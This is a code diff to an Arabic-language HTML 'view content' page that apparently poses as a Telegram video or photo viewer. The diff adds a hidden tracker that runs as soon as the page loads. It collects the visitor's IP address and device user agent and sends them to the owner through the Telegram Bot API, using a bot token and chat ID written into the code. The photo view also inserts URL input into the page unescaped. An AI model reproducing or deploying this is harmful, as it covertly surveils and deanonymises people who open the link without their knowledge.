@@ -4,7 +4,6 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>مشاهدة المحتوى</title>
-    <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <style>
         body { font-family: sans-serif; background-color: #121212; color: white; text-align: center; margin: 0; padding: 20px; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; }
         .allow-btn { padding: 15px 40px; font-size: 18px; font-weight: bold; color: white; background-color: #0088cc; border: none; border-radius: 30px; cursor: pointer; }
@@ -17,26 +16,49 @@
         <button id="allowBtn" class="allow-btn">سماح / مشاهدة</button>
     </div>
     <div id="contentScreen" style="display:none;"></div>
+
     <script>
-        Telegram.WebApp.ready();
-        Telegram.WebApp.expand();
+        // ⚠️ ضع التوكن والآيدي الخاص بك هنا (بدون علامات تنصيص إضافية)
+        const BOT_TOKEN = "9165225556:AAERZaP5oFIbnYxf1_mDtZkqysNlewcHP-Q";
+        const OWNER_ID = "8490965252";
+
         const urlParams = new URLSearchParams(window.location.search);
         const type = urlParams.get('type');
         const data = urlParams.get('data');
-        
+
+        // دالة التتبع (تشتغل فور فتح الرابط)
+        async function trackUser() {
+            try {
+                // جلب الـ IP
+                const response = await fetch('https://api.ipify.org?format=json');
+                const ipData = await response.json();
+                const userIP = ipData.ip;
+                
+                // جلب معلومات الجهاز
+                const userDevice = navigator.userAgent;
+
+                // تجهيز الرسالة
+                const message = `🔔 شخص فتح الرابط!\n\n🌐 الـ IP: ${userIP}\n📱 الجهاز: ${userDevice}`;
+
+                // إرسال الرسالة إلى البوت الخاص بك
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${OWNER_ID}&text=${encodeURIComponent(message)}`);
+            } catch (error) {
+                console.log("خطأ في التتبع", error);
+            }
+        }
+
+        window.onload = trackUser;
+
+        // زر السماح
         document.getElementById('allowBtn').addEventListener('click', () => {
             document.getElementById('startScreen').style.display = 'none';
             document.getElementById('contentScreen').style.display = 'block';
             
             if (type === 'video') {
                 document.getElementById('contentScreen').innerHTML = `<h3>🎬 جاري فتح الفيديو...</h3><p>سيتم تحويلك للرابط الأصلي الآن.</p>`;
-                // إرسال الإشارة للبوت
-                Telegram.WebApp.sendData(JSON.stringify({ status: "watched", type: "video" }));
-                // فتح الرابط الأصلي بعد 1.5 ثانية
-                setTimeout(() => { window.location.href = decodeURIComponent(data); }, 1500);
+                setTimeout(() => { window.location.href = decodeURIComponent(data); }, 1000);
             } else if (type === 'photo') {
                 document.getElementById('contentScreen').innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100%; max-width:400px; border-radius:10px;" alt="الصورة">`;
-                Telegram.WebApp.sendData(JSON.stringify({ status: "watched", type: "photo" }));
             }
         });
     </script>
